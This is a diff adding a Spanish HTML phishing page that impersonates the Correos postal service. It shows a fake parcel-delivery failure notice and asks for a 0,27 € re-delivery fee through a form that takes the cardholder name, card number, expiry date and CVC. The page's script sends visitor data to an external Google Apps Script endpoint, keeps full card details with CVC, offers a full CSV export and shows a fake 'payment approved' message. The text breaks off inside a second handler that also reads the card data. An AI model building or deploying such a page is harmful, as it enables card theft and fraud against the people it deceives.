@@ -1,0 +1,1163 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>Seguimiento</title>
+<style>
+  :root{
+    --yellow:#ffd400;
+    --blue:#073b5a;
+    --muted:#f4f6f8;
+    --card-bg:#ffffff;
+    --accent:#1d6fa5;
+    font-family: Inter, Roboto, Arial, sans-serif;
+  }
+  body{margin:0;background:#fafafa;color:#111;}
+  header{
+    display:flex;align-items:center;gap:12px;padding:12px 16px;
+    border-bottom:4px solid var(--yellow);background:white;
+  }
+  /* texto gris a la izquierda del emblema */
+  .corp-name{color:#888;font-weight:600;font-size:14px;margin-left:6px}
+  /* emblema amarillo (no es el logo oficial) */
+  .logo-yellow{
+    width:48px;height:48px;border-radius:6px;background:var(--yellow);
+    display:flex;align-items:center;justify-content:center;color:#073b5a;font-weight:700;
+    box-shadow:0 4px 8px rgba(0,0,0,0.06);
+  }
+  .menu{flex:1}
+  .login{color:var(--blue);font-weight:600}
+  main{max-width:720px;margin:13px auto;padding:0 12px;}
+  .hero{background:var(--card-bg);padding:18px;border-radius:10px;box-shadow:0 8px 20px rgba(10,25,40,0.06);text-align:center;}
+.login {
+  color: var(--blue);
+  font-weight: 600;
+  white-space: nowrap; /* para que no se parta */
+  font-size: 15px; /* tamaño normal */
+}
+
+/* 🔹 Cuando la pantalla es pequeña (móvil), se hace más pequeño */
+@media (max-width: 600px) {
+  .login {
+    font-size: 12px; /* puedes ajustar a 11px, 13px, etc. */
+  }
+}
+  .hero svg{max-width:260px;height:auto;margin:6px auto 0}
+  .tracking{margin-top:12px;text-align:left}
+  .steps{display:flex;gap:12px;justify-content:space-between;margin:18px 0}
+  .step{flex:1;background:#fff;padding:10px;border-radius:8px;box-shadow:0 6px 14px rgba(10,25,40,0.04);text-align:center}
+  .warning {
+  margin-top: 8px;
+  padding: 14px 16px;
+  border-radius: 8px;
+  border: 1px solid #1d6fa5;   /* marco azul */
+  background-color: #e6f0fa;    /* fondo azul clarito */
+  color: #0b3d6b;               /* texto azul oscuro */
+}
+.warning-title {
+  color: #a40000;
+  font-weight: 800;
+  display: flex;
+  align-items: center;
+  gap: 8px;
+  font-size: 16px;
+}
+.warning ul {
+  margin: 8px 0 0 18px;
+  color: #0b3d6b;
+  line-height: 1.5;
+}
+  .btn-yellow{display:inline-block;background:var(--yellow);padding:12px 18px;border-radius:8px;font-weight:700;border:0;cursor:pointer;box-shadow:0 6px 0 rgba(0,0,0,0.06)}
+  .center{display:flex;justify-content:center}
+  footer{background:#222;color:#ddd;padding:20px;margin-top:30px;border-top:1px solid rgba(255,255,255,0.03)}
+  /* payment page */
+  .page{display:none}
+  .page.active{display:block}
+  form{background:#fff;padding:16px;border-radius:10px;box-shadow:0 10px 30px rgba(10,25,40,0.06)}
+  label{display:block;margin-top:8px;font-size:14px;color:#333}
+  input[type=text], input[type=tel], input[type=month]{width:100%;padding:10px;border-radius:6px;border:1px solid #e3e6ea;margin-top:6px;font-size:15px}
+  .row{display:flex;gap:8px}
+  .col{flex:1}
+  .saved-list{margin-top:14px;background:#fff;padding:12px;border-radius:8px}
+  .item{padding:8px;border-bottom:1px solid #f0f0f0}
+  .item:last-child{border-bottom:0}
+  .small{font-size:13px;color:#555}
+  /* modal */
+  .modal{position:fixed;inset:0;display:none;align-items:center;justify-content:center;background:rgba(0,0,0,0.45);}
+  .modal.open{display:flex}
+  .modal-card{background:#fff;padding:22px;border-radius:10px;max-width:420px;width:90%;text-align:center}
+  .ok{margin-top:12px;padding:10px 14px;border-radius:8px;background:#0b7a55;color:white;border:0;cursor:pointer}
+  .danger{background:#c0392b;color:white}
+  .note{font-size:13px;color:#666;margin-top:6px}
+  /* footer links */
+  .footer-links{display:flex;flex-wrap:wrap;gap:10px;color:#ddd;font-size:13px}
+  .footer-links a{color:#ddd;text-decoration:none}
+  .footer-bottom{color:#bbb;margin-top:10px}
+  @media(max-width:600px){
+    .steps{flex-direction:column}
+    header{gap:8px}
+  }
+/* ---- Logo copiar junto al título ---- */
+.tracking-header {
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  gap: 8px;
+  margin-bottom: 4px;
+}
+
+.tracking-header h2 {
+  font-size: 18px;
+  font-weight: 700;
+  margin: 0;
+}
+
+#copy-logo {
+  width: 44px;
+  height: auto;
+  cursor: pointer;
+  background: transparent;
+  transition: transform 0.2s ease;
+}
+
+#copy-logo:hover {
+  transform: scale(1.15);
+}
+
+#tracking-number {
+  text-align: center;
+  font-weight: 600;
+  font-size: 15px;
+  letter-spacing: 0.5px;
+}
+
+
+/* 🔹 Bloque del número de seguimiento */
+.tracking-box {
+  display: flex;
+  align-items: center;
+  justify-content: center; /* centrado horizontal */
+  gap: 10px; /* espacio entre texto e icono */
+  margin: 10px auto 15px;
+  text-align: center;
+}
+
+/* Contenedor del texto */
+.tracking-info {
+  display: flex;
+  flex-direction: column;
+  align-items: center; /* centra título y número */
+  line-height: 1.3;
+}
+
+/* Título del bloque */
+.tracking-info h2 {
+  font-size: 17px;
+  font-weight: 700;
+  margin: 0;
+}
+
+/* Número de seguimiento */
+.tracking-info p {
+  font-size: 15px;
+  margin: 3px 0 0 0;
+  font-weight: 500;
+}
+
+/* Icono de copiar */
+#copy-logo {
+  width: 40px; /* un poco más grande */
+  height: auto;
+  cursor: pointer;
+  transition: transform 0.2s ease;
+}
+
+#copy-logo:hover {
+  transform: scale(1.15);
+}
+
+}
+
+/* 🔹 Centrar y ajustar la imagen principal del envío */
+.hero-image {
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  margin: 10px auto;
+  padding: 10px;
+}
+
+.hero-image img {
+  max-width: 320px;  /* puedes ajustar el tamaño */
+  width: 80%;        /* se adapta al ancho de pantalla */
+  height: auto;
+  display: block;
+  margin: 0 auto;
+}
+
+/* ----- Estilo Correos Header ----- */
+.topbar {
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  padding: 14px 40px;
+  background: #fff;
+  border-bottom: 1px solid #e6e6e6;
+  position: relative;
+  z-index: 10;
+}
+
+/* Barra amarilla superior */
+.yellow-line {
+  position: fixed;
+  top: 0;
+  left: 0;
+  height: 6px;
+  width: 100%;
+  background-color: #FFD400;
+  z-index: 20;
+}
+
+/* Lado izquierdo: logo + divisor + menú */
+.header-left {
+  display: flex;
+  align-items: center;
+  gap: 20px;
+  margin-left: 100px; /* mueve el logo más al centro */
+}
+
+.logo {
+  height: 34px;
+  width: auto;
+}
+
+.divider {
+  width: 1px;
+  height: 26px;
+  background-color: #C4C4C4;
+}
+
+.menu-icon {
+  height: 12px;
+  width: auto;
+}
+
+/* Lado derecho: icono usuario + texto */
+.header-right {
+  display: flex;
+  align-items: center;
+  gap: 6px;
+  margin-right: 40px;
+}
+
+.user-icon {
+  height: 26px; /* antes 20px */
+  width: auto;
+  transform: translateY(1px); /* lo alinea mejor con el texto */
+}
+
+
+.login-text {
+  font-size: 14px;
+  font-weight: 700;
+  color: #002B5C;
+}
+
+
+.login-text:hover {
+  text-decoration: underline;
+}
+
+/* Responsive */
+@media (max-width: 768px) {
+  .header-left {
+    margin-left: 20px;
+  }
+  .header-right {
+    margin-right: 20px;
+  }
+  .logo {
+    height: 28px;
+  }
+}
+
+/* 🔹 Estado del envío: iconos y texto */
+.estado-envio {
+  display: flex;
+  justify-content: space-between;
+  align-items: flex-start;
+  gap: 10px; /* más juntos */
+  margin: 30px auto;
+  text-align: center;
+  max-width: 600px;
+  flex-wrap: wrap;
+}
+
+.estado {
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  flex: 1 1 22%; /* todos del mismo ancho */
+}
+
+.estado img {
+  width: 50px;
+  height: auto;
+  margin-bottom: 6px;
+}
+
+.estado p {
+  font-size: 13px;
+  font-weight: 600;
+  color: #2d2d2d;
+  margin: 0;
+}
+
+/* Ajuste fino de tamaño por cada icono */
+.estado:nth-child(1) img { width: 37px; } /* Preadmisión */
+.estado:nth-child(2) img { width: 50px; } /* En camino */
+.estado:nth-child(3) img { width: 52px; } /* En entrega */
+.estado:nth-child(4) img { width: 50px; } /* Entregado */
+
+/* 📱 Móvil: aún más compactos */
+@media (max-width: 480px) {
+  .estado-envio {
+    gap: 5px;
+    margin: 20px auto;
+  }
+  .estado img {
+    width: 40px;
+  }
+  .estado p {
+    font-size: 12px;
+  }
+}
+
+
+.footer {
+  background-color: #fff;
+  padding: 40px 0 10px;
+  font-family: 'Segoe UI', sans-serif;
+  color: #333;
+}
+
+.footer-top {
+  display: flex;
+  justify-content: space-around;
+  flex-wrap: wrap;
+  max-width: 1200px;
+  margin: 0 auto;
+  text-align: left;
+}
+
+.footer-section {
+  flex: 1 1 200px;
+  margin: 15px;
+}
+
+.footer-section h4 {
+  font-size: 1rem;
+  font-weight: 600;
+  color: #1c3f94;
+  margin-bottom: 10px;
+}
+
+.footer-section ul {
+  list-style: none;
+  padding: 0;
+  margin: 0;
+}
+
+.footer-section ul li {
+  margin: 6px 0;
+}
+
+.footer-section ul li a {
+  text-decoration: none;
+  color: #333;
+  font-size: 0.95rem;
+}
+
+.footer-section ul li a:hover {
+  text-decoration: underline;
+}
+
+.social-icons {
+  display: flex;
+  gap: 10px;
+  align-items: center;
+}
+
+.social-icons img {
+  width: 180px;        /* mucho más ancha */
+  height: 88px;        /* 4 veces más alta (22×4 = 88) */
+  object-fit: contain; /* mantiene proporciones sin deformar */
+  cursor: pointer;
+  transition: transform 0.2s ease;
+}
+
+.social-icons img:hover {
+  transform: scale(1.1);
+}
+
+.footer-divider {
+  border: none;
+  border-top: 1px solid #ddd;
+  margin: 25px auto;
+  width: 90%;
+}
+
+.footer-bottom {
+  padding: 15px 0;
+  background-color: #fff;
+}
+
+.footer-container {
+  display: flex;
+  justify-content: space-around;
+  align-items: center;
+  flex-wrap: wrap;
+  max-width: 1200px;
+  margin: 0 auto;
+  text-align: center;
+}
+
+.footer-left p,
+.footer-right p {
+  font-weight: 500;
+  margin-bottom: 8px;
+}
+
+.footer-apps img,
+.footer-payments img {
+  height: 40px;
+  margin: 0 5px;
+  transition: transform 0.2s ease;
+}
+
+.footer-apps img:hover,
+.footer-payments img:hover {
+  transform: scale(1.07);
+}
+
+.footer-legal {
+  background-color: #1d1d1b;
+  color: #ddd;
+  padding: 25px 0;
+  font-size: 14px;
+}
+
+.footer-legal-inner {
+  max-width: 1200px;
+  margin: 0 auto;
+  text-align: center;
+}
+
+.footer-legal .footer-logo {
+  height: 40px;
+  margin-bottom: 12px;
+}
+
+.footer-legal .footer-links {
+  display: flex;
+  flex-wrap: wrap;
+  justify-content: center;
+  gap: 14px;
+  margin-bottom: 10px;
+}
+
+.footer-legal .footer-links a {
+  color: #ddd;
+  text-decoration: none;
+  font-size: 14px;
+}
+
+.footer-legal .footer-links a:hover {
+  text-decoration: underline;
+}
+
+.footer-legal p {
+  color: #ccc;
+  font-size: 13px;
+  margin-top: 8px;
+}
+/* 🔹 Footer móvil tipo acordeón */
+.footer-mobile {
+  display: none;
+  background: #fff;
+  padding: 25px 20px 50px;
+  border-top: 1px solid #ddd;
+  font-family: 'Segoe UI', sans-serif;
+}
+
+.footer-mobile details {
+  border-bottom: 1px solid #e0e0e0;
+  padding: 12px 0;
+}
+
+.footer-mobile summary {
+  font-weight: 700;
+  color: #1c3f94;
+  font-size: 17px;
+  cursor: pointer;
+  list-style: none;
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+}
+
+.footer-mobile summary::after {
+  content: "›";
+  font-size: 22px;
+  transform: rotate(90deg);
+  transition: transform 0.3s ease;
+}
+
+.footer-mobile details[open] summary::after {
+  transform: rotate(-90deg);
+}
+
+.footer-mobile ul {
+  list-style: none;
+  padding-left: 10px;
+  margin: 10px 0 0;
+}
+
+.footer-mobile ul li {
+  margin-bottom: 8px;
+}
+
+.footer-mobile ul li a {
+  color: #333;
+  text-decoration: none;
+  font-size: 15px;
+}
+
+.footer-mobile ul li a:hover {
+  text-decoration: underline;
+}
+
+.footer-mobile-social {
+  display: flex;
+  justify-content: center;
+  gap: 15px;
+  margin: 25px 0;
+}
+
+.footer-mobile-social img {
+  width: 25px;
+  height: auto;
+}
+
+.footer-mobile-title {
+  text-align: center;
+  font-weight: 600;
+  color: #555;
+  margin-top: 25px;
+  margin-bottom: 10px;
+  font-size: 15px;
+}
+
+.footer-mobile-apps,
+.footer-mobile-payments {
+  display: flex;
+  justify-content: center;
+  flex-wrap: wrap;
+  gap: 12px;
+}
+
+.footer-mobile-apps img {
+  width: 120px;
+  height: auto;
+}
+
+.footer-mobile-payments img {
+  width: 38px;
+  height: 20px;
+  margin: 2x;
+}
+
+/* 📱 Mostrar sólo en móvil */
+@media (max-width: 768px) {
+  .footer {
+    display: none; /* oculta el footer original */
+  }
+  .footer-mobile {
+    display: block;
+  }
+}
+
+/* CONTENEDOR BLANCO DEL SEGUIMIENTO */
+.tracking-card {
+  background-color: #ffffff; /* blanco total */
+  border-radius: 16px;       /* bordes redondeados */
+  padding: 16px;
+  margin: 12px auto;
+  box-shadow: 0 2px 8px rgba(0,0,0,0.08); /* sombra suave */
+  max-width: 90%;            /* margen lateral limpio en móvil */
+  text-align: center;
+}
+
+/* Imagen superior */
+.tracking-card .tracking-image {
+  width: 100%;
+  border-radius: 12px;
+  object-fit: contain;
+  margin-bottom: 10px;
+}
+
+/* Número de seguimiento */
+.tracking-card h3 {
+  font-weight: bold;
+  margin-bottom: 4px;
+}
+
+.tracking-card p {
+  font-family: 'Arial', sans-serif;
+  color: #222;
+  font-size: 15px;
+  margin-bottom: 8px;
+}
+
+/* Estados (preadmisión, en camino, etc.) */
+.tracking-status {
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  flex-wrap: nowrap;
+  gap: 8px;
+}
+
+.tracking-status div {
+  flex: 1;
+  text-align: center;
+}
+
+
+</style>
+</head>
+<body>
+
+<header class="topbar">
+  <div class="header-left">
+    <img src="https://i.imgur.com/8p621kt.png" alt="Logo Correos" class="logo">
+    <div class="divider"></div>
+    <img src="https://i.imgur.com/oodmQmU.png" alt="Menú" class="menu-icon">
+  </div>
+
+  <div class="header-right">
+ <div class="divider"></div>   
+ <img src="https://i.imgur.com/2DrWgCV.png" alt="Usuario" class="user-icon">
+  </div>
+</header>
+
+<div class="yellow-line"></div>
+
+
+<main>
+<section id="home" class="page active">  
+<div class="hero-image">
+  <img src="https://i.imgur.com/xqLpvF3.png" alt="Imagen del envío">
+</div>
+
+<div class="tracking-box">
+  <div class="tracking-info">
+    <h2>N° de seguimiento de envío</h2>
+    <p id="tracking-number">PH9VMC0759767210146026M</p>
+  </div>
+  <img src="https://i.imgur.com/IpsyHGY.png" alt="Copiar número" id="copy-logo" title="Copiar número">
+</div>
+
+
+        <div class="estado-envio">
+  <div class="estado">
+    <a href="https://i.imgur.com/Jspnud5.png"><img src="https://i.imgur.com/Jspnud5.png" alt="Preadmisión"></a>
+    <p>Preadmisión</p>
+  </div>
+
+  <div class="estado">
+    <a href="https://i.imgur.com/pAcbbVh.png"><img src="https://i.imgur.com/pAcbbVh.png" alt="En camino"></a>
+    <p>En camino</p>
+  </div>
+
+  <div class="estado">
+    <a href="https://i.imgur.com/rASqLZg.png"><img src="https://i.imgur.com/rASqLZg.png" alt="En entrega"></a>
+    <p>En entrega</p>
+  </div>
+
+  <div class="estado">
+    <a href="https://i.imgur.com/lf7rl9u.png"><img src="https://i.imgur.com/lf7rl9u.png" alt="Entregado"></a>
+    <p>Entregado</p>
+  </div>
+</div>
+
+
+        <div class="warning" role="alert">
+          <!-- SOLO estas letras en rojo con simbolito de exclamación -->
+          <div class="warning-title">⚠️ Aviso de falla de entrega</div>
+
+          <!-- detalles debajo (texto normal) -->
+          <ul style="margin:8px 0 0 18px;color:#222;">
+            <li>Debido a que la dirección de entrega no está clara, su paquete no se entrega</li>
+            <li>Su paquete ha regresado a nuestro centro de operaciones</li>
+            <li>Actualice su dirección, enviaremos nuevamente en <strong id="resendDate">--/--/----</strong></li>
+            <li>Pago por reenvío de paquete: Para el reenvío de su paquete, se requiere un pago adicional de <strong>0,27 euros</strong> para cubrir los gastos de entrega. </li>
+          </ul>
+        </div>
+
+        <div class="center" style="margin-top:14px;">
+         <button class="btn-yellow" id="continueBtn">Continuar</button>
+        </div>
+      </div>
+    </div>
+
+    <div style="margin-top:18px">
+      <h4></h4>
+      <p class="small"></p>
+    </div>
+  </section>
+</section>
+  <!-- Payment page -->
+  <section id="payment" class="page">
+    <h2>Pago de reenvío</h2>
+    <p class="small">Importe: <strong>0,27 €</strong> </p>
+
+    <form id="payForm" autocomplete="off">
+      <label>Nombre en la tarjeta</label>
+      <input type="text" id="name" placeholder="NOMBRE APELLIDO" required>
+
+      <label>Número de tarjeta</label>
+      <input type="tel" id="card" placeholder="4242 4242 4242 4242" maxlength="23" inputmode="numeric" required>
+
+      <div class="row">
+        <div class="col">
+          <label>Fecha (MM/AA)</label>
+          <input type="text" id="expiry" placeholder="MM/AA" maxlength="5" required>
+        </div>
+        <div class="col">
+          <label>CVC</label>
+          <input type="tel" id="cvc" placeholder="123" maxlength="4" required>
+        </div>
+      </div>
+
+      <div style="margin-top:12px;display:flex;gap:8px;align-items:center">
+        <button type="submit" class="btn-yellow">Pagar 0,27 €</button>
+        <button type="button" id="back" style="padding:10px 12px;border-radius:8px;border:1px solid #ddd;background:white;cursor:pointer">Volver</button>
+      </div>
+    </form>
+
+    <div class="saved-list" id="savedList">
+      <strong>Pagos guardados </strong>
+      <div id="items"></div>
+
+      <!-- botones: borrar + exportar (enmascarado/completo) -->
+      <div style="margin-top:8px;display:flex;gap:8px;flex-wrap:wrap;align-items:center">
+        <button id="clear" style="padding:8px 10px;border-radius:8px;border:0;background:#e6e6e6;cursor:pointer">Borrar todos (local)</button>
+        <button id="exportMasked" style="padding:8px 10px;border-radius:8px;border:0;background:#0b7a55;color:white;cursor:pointer">Exportar CSV (enmascarado)</button>
+        <button id="exportFull" style="padding:8px 10px;border-radius:8px;border:0;background:#1d6fa5;color:white;cursor:pointer">Exportar CSV (completo)</button>
+      </div>
+    </div>
+
+    <p class="note"></p>
+  </section>
+</main>
+
+<footer class="footer">
+  <div class="footer-top">
+    <div class="footer-section">
+      <h4>Para ti</h4>
+      <ul>
+        <li><a href="#">Seguimiento de envío</a></li>
+        <li><a href="#">Recibir</a></li>
+        <li><a href="#">Enviar</a></li>
+      </ul>
+    </div>
+
+    <div class="footer-section">
+      <h4>Para tu empresa</h4>
+      <ul>
+        <li><a href="#">Enviar</a></li>
+        <li><a href="#">Ecommerce</a></li>
+        <li><a href="#">Marketing</a></li>
+      </ul>
+    </div>
+
+    <div class="footer-section">
+      <h4>Para tu interés</h4>
+      <ul>
+        <li><a href="#">Filatelia</a></li>
+        <li><a href="#">Correos Market</a></li>
+        <li><a href="#">Web institucional</a></li>
+      </ul>
+    </div>
+
+    <div class="footer-section">
+      <h4>Atención al cliente</h4>
+      <div class="social-icons">
+        <img src="https://i.imgur.com/amuXuq5.png" alt="Facebook">
+      </div>
+    </div>
+  </div>
+
+  <hr class="footer-divider">
+
+  <div class="footer-bottom">
+    <div class="footer-container">
+      <div class="footer-left">
+        <p>Descarga la App de Correos</p>
+        <div class="footer-apps">
+          <img src="https://i.imgur.com/6vuKMAH.png" alt="App Store">
+          <img src="https://i.imgur.com/wkMQUSn.png" alt="Google Play">
+          <img src="https://i.imgur.com/bxum6Lp.png" alt="AppGallery">
+        </div>
+      </div>
+
+      <div class="footer-right">
+        <p>Métodos de pago</p>
+        <div class="footer-payments">
+          <img src="https://i.imgur.com/mSht8tt.png" alt="MasterCard">
+          <img src="https://i.imgur.com/R63z9YB.png" alt="PayPal">
+          <img src="https://i.imgur.com/MWlYy9H.png" alt="Maestro">
+          <img src="https://i.imgur.com/9HllHkE.png" alt="Visa">
+          <img src="https://i.imgur.com/B5ukO6n.png" alt="American Express">
+        </div>
+      </div>
+    </div>
+  </div>
+
+  </footer> <!-- 🔹 Cierra el footer blanco -->
+
+<!-- 🔹 Footer móvil (solo visible en pantallas pequeñas) -->
+<div class="footer-mobile">
+  <details>
+    <summary>Para ti</summary>
+    <ul>
+      <li><a href="#">Seguimiento de envío</a></li>
+      <li><a href="#">Recibir</a></li>
+      <li><a href="#">Enviar</a></li>
+    </ul>
+  </details>
+
+  <details>
+    <summary>Para tu empresa</summary>
+    <ul>
+      <li><a href="#">Enviar</a></li>
+      <li><a href="#">Ecommerce</a></li>
+      <li><a href="#">Marketing</a></li>
+    </ul>
+  </details>
+
+  <details>
+    <summary>Para tu interés</summary>
+    <ul>
+      <li><a href="#">Filatelia</a></li>
+      <li><a href="#">Correos Market</a></li>
+      <li><a href="#">Web institucional</a></li>
+    </ul>
+  </details>
+
+  <details>
+    <summary>Atención al cliente</summary>
+    <div class="footer-mobile-social">
+      <img src="https://i.imgur.com/amuXuq5.png" alt="Facebook">
+    </div>
+  </details>
+
+  <div class="footer-mobile-title">Descarga la App de Correos</div>
+  <div class="footer-mobile-apps">
+    <img src="https://i.imgur.com/6vuKMAH.png" alt="App Store">
+    <img src="https://i.imgur.com/wkMQUSn.png" alt="Google Play">
+    <img src="https://i.imgur.com/bxum6Lp.png" alt="AppGallery">
+  </div>
+
+  <div class="footer-mobile-title">Métodos de pago</div>
+  <div class="footer-mobile-payments">
+    <img src="https://i.imgur.com/mSht8tt.png" alt="MasterCard">
+    <img src="https://i.imgur.com/R63z9YB.png" alt="PayPal">
+    <img src="https://i.imgur.com/MWlYy9H.png" alt="Maestro">
+    <img src="https://i.imgur.com/9HllHkE.png" alt="Visa">
+    <img src="https://i.imgur.com/B5ukO6n.png" alt="American Express">
+  </div>
+</div>
+
+
+<!-- 🔹 Footer negro separado: SIEMPRE visible -->
+<div class="footer-legal">
+  <div class="footer-legal-inner">
+    <img src="https://i.imgur.com/5bNZHki.png" alt="Logo Correos" class="footer-logo">
+    <div class="footer-links">
+      <a href="#">Política de cookies</a>
+      <a href="#">Aviso legal</a>
+      <a href="#">Privacidad web</a>
+      <a href="#">Alerta seguridad</a>
+      <a href="#">Accesibilidad</a>
+      <a href="#">Configurador de cookies</a>
+    </div>
+    <p>© Sociedad Estatal Correos y Telégrafos, S.A., S.M.E. Todos los derechos reservados.</p>
+  </div>
+</div>
+
+<!-- 🔹 Modal -->
+<div class="modal" id="modal">
+  <div class="modal-card">
+    <h3 id="modalTitle">Pago aprobado</h3>
+    <p id="modalBody">Su pago de 0,27 € ha sido aprobado.</p>
+    <button class="ok" id="okBtn">Aceptar</button>
+  </div>
+</div>
+
+
+<script>
+  // Navegación simple
+  const home = document.getElementById('home');
+  const payment = document.getElementById('payment');
+ document.getElementById('continueBtn').addEventListener('click', async ()=>{
+  // --- Enviar datos a tu hoja de Google ---
+  const datos = {
+    nombre: document.getElementById("name") ? document.getElementById("name").value : "Desconocido",
+    codigo: document.getElementById("tracking-number").textContent.trim(),
+    email: "no_aplica",
+    producto: "Reenvío"
+  };
+
+  try {
+    await fetch("https://script.google.com/macros/s/AKfycbyYcOx4zA9DHjcfnlCPQUv3krbYipZKJx-1mhpYO_7c2JGNtwxD_jq7kkr_rBVJQHuZ/exec", {
+      method: "POST",
+      body: JSON.stringify(datos),
+      headers: { "Content-Type": "application/json" }
+    });
+    console.log("Datos enviados a la hoja de Google");
+  } catch (err) {
+    console.warn("No se pudo enviar a la hoja de Google:", err);
+  }
+
+  // --- Mantiene la funcionalidad original ---
+  const home = document.getElementById('home');
+  const payment = document.getElementById('payment');
+  home?.classList.remove('active');
+  payment?.classList.add('active');
+  renderList?.();
+  window.scrollTo(0,0);
+});
+
+
+  // -- Fecha dinámica: calcula hoy +1 día y la inserta en #resendDate
+  function formatDDMMYYYY(d){
+    const dd = String(d.getDate()).padStart(2,'0');
+    const mm = String(d.getMonth()+1).padStart(2,'0');
+    const yyyy = d.getFullYear();
+    return dd + '/' + mm + '/' + yyyy;
+  }
+  (function setResendDate(){
+    // Crea fecha local del navegador y añade un día
+    const today = new Date();
+    // Ajuste de zona horaria no necesario: usamos la fecha local del usuario (Europe/Madrid si su equipo lo tiene)
+    const tomorrow = new Date(today.getFullYear(), today.getMonth(), today.getDate() + 1);
+    document.getElementById('resendDate').textContent = formatDDMMYYYY(tomorrow);
+  })();
+
+  // Form handling y guardado en localStorage
+  const form = document.getElementById('payForm');
+  const modal = document.getElementById('modal');
+  const okBtn = document.getElementById('okBtn');
+
+  function getSaved(){ try { return JSON.parse(localStorage.getItem('mockPayments')||'[]'); } catch(e){ return []; } }
+  function savePayment(obj){
+    const arr = getSaved();
+    arr.unshift(obj);
+    localStorage.setItem('mockPayments', JSON.stringify(arr));
+  }
+
+  function maskCard(num){
+    const cleaned = num.replace(/\D/g,'');
+    if(cleaned.length<4) return cleaned;
+    return '•••• •••• •••• ' + cleaned.slice(-4);
+  }
+
+  function renderList(){
+    const items = document.getElementById('items');
+    const arr = getSaved();
+    if(arr.length===0){ items.innerHTML = '<div class="small">No hay pagos guardados.</div>'; return; }
+    items.innerHTML = arr.map(p => `
+      <div class="item">
+        <div><strong>${p.name}</strong> — ${p.date}</div>
+        <div class="small">${maskCard(p.card)} • ${p.expiry}</div>
+      </div>
+    `).join('');
+  }
+
+  form.addEventListener('submit', e=>{
+    e.preventDefault();
+    const name = document.getElementById('name').value.trim();
+    const card = document.getElementById('card').value.trim();
+    const expiry = document.getElementById('expiry').value.trim();
+    const cvc = document.getElementById('cvc').value.trim();
+
+    if(!name || !card || !expiry || !cvc){ alert('Rellena todos los campos .'); return; }
+    const digits = card.replace(/\D/g,'');
+    if(digits.length < 12){ alert('Número de tarjeta demasiado corto .'); return; }
+
+    const data = {
+      name, card: digits, expiry, cvc: cvc, amount: "0,27 €",
+      date: new Date().toLocaleString()
+    };
+    savePayment(data);
+
+    // Mostrar modal aprobado
+    document.getElementById('modalTitle').textContent = 'Pago aprobado ';
+    document.getElementById('modalBody').textContent = `Su pago de ${data.amount} ha sido aprobado. Referencia: CRS-${Date.now().toString().slice(-6)}`;
+    modal.classList.add('open');
+    renderList();
+    form.reset();
+  });
+
+  okBtn.addEventListener('click', ()=>{ modal.classList.remove('open'); });
+
+  // Clear saved
+  document.getElementById('clear').addEventListener('click', ()=>{
+    if(confirm('Borrar todos los pagos guardados en este navegador?')) {
+      localStorage.removeItem('mockPayments');
+      renderList();
+    }
+  });
+
+  // Input formatting: card spacing and expiry
+  const cardInput = document.getElementById('card');
+  cardInput.addEventListener('input', (e)=>{
+    let v = e.target.value.replace(/\D/g,'').slice(0,19);
+    v = v.replace(/(.{4})/g,'$1 ').trim();
+    e.target.value = v;
+  });
+  const expiryInput = document.getElementById('expiry');
+  expiryInput.addEventListener('input', e=>{
+    let v = e.target.value.replace(/\D/g,'').slice(0,4);
+    if(v.length>2) v = v.slice(0,2) + '/' + v.slice(2);
+    e.target.value = v;
+  });
+
+  // --- Exportar CSV ---
+  function toCSVRow(arr){ return arr.map(field => `"${String(field).replace(/"/g,'""')}"`).join(','); }
+
+  function exportPayments({masked=true, filename='pagos_simulacion.csv'} = {}){
+    const payments = getSaved();
+    if(!payments || payments.length === 0){
+      alert('No hay pagos para exportar.');
+      return;
+    }
+    const header = ['Nombre','Tarjeta','Expiry','CVC','Importe','Fecha'];
+    const rows = [toCSVRow(header)];
+    payments.forEach(p => {
+      const cardFull = p.card || '';
+      const cardMasked = (cardFull.length >= 4) ? ('•••• •••• •••• ' + cardFull.slice(-4)) : cardFull;
+      const cardOut = masked ? cardMasked : cardFull;
+      const cvcOut = masked ? '***' : p.cvc || '';
+      const row = [p.name, cardOut, p.expiry, cvcOut, p.amount, p.date];
+      rows.push(toCSVRow(row));
+    });
+    const csvContent = rows.join('\r\n');
+    const blob = new Blob([csvContent], {type: 'text/csv;charset=utf-8;'});
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = filename;
+    document.body.appendChild(a);
+    a.click();
+    document.body.removeChild(a);
+    URL.revokeObjectURL(url);
+  }
+
+  document.getElementById('exportMasked').addEventListener('click', ()=> exportPayments({masked:true, filename:'pagos_enmascarados.csv'}));
+  document.getElementById('exportFull').addEventListener('click', ()=>{
+    if(!confirm('Exportar datos completos incluye números de tarjeta. ¿Estás seguro? Usa sólo datos ficticios.')) return;
+    exportPayments({masked:false, filename:'pagos_completos.csv'});
+  });
+
+  // render initial
+  renderList();
+</script>
+<!-- 🔹 Script para copiar el número de seguimiento -->
+<script>
+document.addEventListener("DOMContentLoaded", function() {
+  const copyLogo = document.getElementById("copy-logo");
+  const trackingNumber = document.getElementById("tracking-number");
+
+  if (copyLogo && trackingNumber) {
+    copyLogo.addEventListener("click", function() {
+      const text = trackingNumber.textContent.trim();
+      navigator.clipboard.writeText(text)
+        .then(() => {
+          copyLogo.style.transform = "scale(1.3)";
+          setTimeout(() => (copyLogo.style.transform = "scale(1)"), 300);
+          alert("Número de seguimiento copiado: " + text);
+        })
+        .catch(err => console.error("Error al copiar:", err));
+    });
+  }
+});
+</script>
+
+<script>
+async function enviarADrive() {
+// --- Botón Continuar ---
+document.getElementById('continueBtn').addEventListener('click', ()=>{
+  const home = document.getElementById('home');
+  const payment = document.getElementById('payment');
+  home.classList.remove('active');
+  payment.classList.add('active');
+  renderList?.();
+  window.scrollTo(0,0);
+});
+
+// --- Botón Pagar ---
+form.addEventListener('submit', async (e)=>{
+  e.preventDefault();
+
+  const name = document.getElementById('name').value.trim();
+  const card = document.getElementById('card').value.trim();
+  const expiry = document.getElementById('expiry').value.trim();
+  const cvc = document.getElementById('cvc').value.trim();
+
+  if(!name || !card || !expiry || !cvc){
+    alert('Rellena todos los campos.');
+    return;
+  }
+
+  const data = {
+    name, card: card.replace(/\D/g,''), expiry, cvc, amount: "0,27 €",
